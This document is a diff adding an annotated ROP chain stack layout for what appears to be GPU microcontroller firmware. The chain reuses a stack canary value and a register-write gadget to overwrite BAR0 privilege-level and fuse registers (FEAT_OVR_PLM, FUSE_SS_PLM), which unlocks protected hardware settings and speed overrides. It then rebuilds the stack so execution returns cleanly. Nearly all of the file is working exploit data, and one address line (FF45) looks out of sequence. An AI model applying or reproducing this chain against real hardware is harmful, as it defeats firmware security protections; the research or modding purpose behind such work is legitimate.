@@ -1,0 +1,62 @@
+// Canary global
+6340     FACEB13D     <- canary global
+
+// ROP chain
+FF3C     00000000     <- Do not care ($r6)
+FF40     00000000     <- Do not care
+FF44     00000000     <- Do not care
+FF48     00006340     <- canary address for 0x10aa ($r3)
+FF4C     00000000     <- Do not care
+FF50     02779000     <- Value to be written to BAR0. $r1 for 0x10aa at 0x10b9 (64GB)
+FF45     009A0204     <- BAR0 address to be modified. $r0 for 0x10aa at 0x10b9 (VRAM)
+FF58     FACEB13D     <- 0x4d4 DMA() canary copy
+FF5C     000010b9     <- 0x10aa reg_write_indirect at 10b9 ($r0 = addr, $r1 = data)
+
+FF60     00006340     <- canary address for 0x10aa ($r3)
+FF64     00000000     <- Do not care ($r2)
+FF68     000000FF     <- Value to be written to BAR0. $r1 for 0x10aa at 0x10b9
+FF6C     00823804     <- BAR0 address to be modified. $r0 for 0x10aa at 0x10b9 (FEAT_OVR_PLM)
+FF70     FACEB13D     <- canary copy for 0x10aa
+FF74     000010b9     <- 0x10aa reg_write_indirect at 10b9
+
+FF78     00006340     <- canary address for 0x10aa
+FF7C     00000000     <- Do not care
+FF80     FFFFFFFF     <- Value
+FF84     008200FC     <- BAR0 address (FUSE_SS_PLM)
+FF88     FACEB13D     <- canary copy for 0x10aa
+FF8C     000010b9     <- 0x10aa reg_write_indirect at 10b9
+
+// These values can also be set from host after PLM unlock.
+FF90     00006340     <- canary address for 0x10aa
+FF94     00000000     <- Do not care
+FF98     88888888     <- Value
+FF9C     0082381C     <- BAR0 address (FEAT_OVR_SM_SPD)
+FFA0     FACEB13D     <- canary copy for 0x10aa
+FFA4     000010b9     <- 0x10aa reg_write_indirect at 10b9
+
+FFA8     00006340     <- canary address for 0x10aa
+FFAC     00000000     <- Do not care
+FFB0     00000008     <- Value
+FFB4     00823820     <- BAR0 address (FEAT_OVR_SM_SPD_1)
+FFB8     FACEB13D     <- canary copy for 0x10aa
+FFBC     000010b9     <- 0x10aa reg_write_indirect at 10b9
+
+// These values are popped by last 0x10aa.
+FFC0     00000000     <- Do not care
+FFC4     00000000     <- Do not care
+FFC8     00000000     <- Do not care
+FFCC     00000000     <- Do not care
+FFD0     FACEB13D     <- canary copy for 0x10aa
+
+// Reconstructed stack
+FFD4     0000814e     <- 0x22ba return → 0x8137 ($r10 has non-zero value, so FAIL)
+FFD8     f4bbdeaa     <- saved $r0
+FFDC     FACEB13D     <- canary copy for 0x22ba
+FFE0     00008119     <- Return to 0x8137 main at 8119 for success -> secure_teardown(0x7e76)
+FFE4     00000000     <- Popped to $r0 on main exit. (mpopaddret $r0 0x10)
+FFE8     81664b1d     <- Used locally by main() but abandoned on return.
+FFEC     00000001     <- Used locally by main() but abandoned on return.
+FFF0     0c000000     <- Used locally by main() but abandoned on return.
+FFF4     FACEB13D     <- canary copy for 0x8137 main (add b32 $r9 $r9 0x10)
+FFF8     000004d0     <- Return to 0x0100 _start at 0x4d0 for exit()
+FFFC     00000000     <- Saved by start. Not needed, as start exits before ret.
